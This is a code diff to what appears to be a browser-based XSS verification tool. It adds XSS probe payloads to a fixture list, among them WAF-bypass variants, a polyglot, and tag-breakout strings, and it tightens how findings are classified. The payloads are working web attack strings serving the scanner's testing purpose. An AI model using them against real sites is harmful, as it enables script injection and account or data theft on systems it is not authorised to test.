@@ -119,6 +119,14 @@ export function contextFixtures(marker) {
     { context: 'script-template', probe: '`${(' + flag + ')}`' },
     { context: 'attribute-url', probe: `javascript:${flag}`, click: true },
     { context: 'mxss-namespace', probe: `<math><mtext><table><mglyph><style><!--</style><img title="--><img src=x onerror="${flag}">">` },
+    { context: 'waf-svg', probe: `<svg><animate onbegin="${flag}" attributeName=x dur=1s>` },
+    { context: 'waf-img', probe: `<img src=x:x onerror="${flag}">` },
+    { context: 'waf-case-slash', probe: `<ScRiPt>${flag}</ScRiPt>` },
+    { context: 'waf-backtick', probe: '<details open ontoggle=`' + flag + '`><summary>x</summary></details>' },
+    { context: 'polyglot', probe: `jaVasCript:/*-/*\`/*\\\`/*'/*"/**/(/* */oNcliCk=${flag} )//%0D%0A%0d%0a//</stYle/</titLe/</teXtaRea/</scRipt/--!>\x3csVg/<sVg/oNloAd=${flag}//>\x3e` },
+    { context: 'attribute-breakout', probe: `"><svg onload="${flag}">` },
+    { context: 'textarea-breakout', probe: `</textarea><svg onload="${flag}">` },
+    { context: 'title-breakout', probe: `</title><svg onload="${flag}">` },
   ];
 }
 
@@ -445,7 +453,7 @@ export class BrowserVerifier {
           const msgHit = obs.evidence.messages?.some((m) => m.data.includes(marker));
           const sinkHit = obs.evidence.sinkWrites?.find((w) => w.value.includes(marker));
           const classification = (msgHit && obs.executed) ? 'CONFIRMED'
-            : msgHit ? 'POTENTIAL' : 'FALSE POSITIVE';
+            : (msgHit && sinkHit) ? 'POTENTIAL' : 'FALSE POSITIVE';
           const evidence = {
             marker, probe, attackerOrigin: 'http://attacker.lab', targetUrl: rawUrl,
             messagesReceived: obs.evidence.messages ?? [], sinkWrites: obs.evidence.sinkWrites ?? [],
